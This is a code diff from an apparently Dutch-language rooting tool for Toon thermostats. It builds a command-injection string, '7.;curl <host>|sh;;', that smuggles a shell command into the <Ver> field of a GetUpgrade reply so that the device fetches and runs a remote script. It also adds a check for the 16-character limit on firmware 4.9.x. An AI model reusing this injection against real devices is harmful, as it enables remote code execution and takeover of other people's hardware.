@@ -509,10 +509,17 @@ class ToonRootRuntime:
                     if int(effective_payload_port) == 80
                     else f"{self.inject_host}:{effective_payload_port}"
                 )
+                inject_cmd = f"7.;curl {inject_target}|sh;;"
+                inject_len = len(inject_cmd)
                 self.log(
                     f"31080 >>> GetUpgrade ontvangen ({', '.join(meta_parts)}) -> "
-                    f"injectie: 7.;curl {inject_target}|sh;; ({len(f'7.;curl {inject_target}|sh;;')} tekens)"
+                    f"commando: {inject_cmd} ({inject_len} tekens)"
                 )
+                if inject_len > 16:
+                    self.log(
+                        f"[LET OP] GetUpgrade <Ver>-string is {inject_len} tekens (>16); "
+                        "op buffer-beperkte firmware (4.9.x) is poort 80 vereist voor 16 tekens (7.;curl r.t|sh;;)."
+                    )
                 ver_str = details["ver"]
                 self.set_status("GetUpgrade verstuurd — wacht tot Toon payload ophaalt...")
                 self._emit_event("upgrade_sent", cn or client_ip)
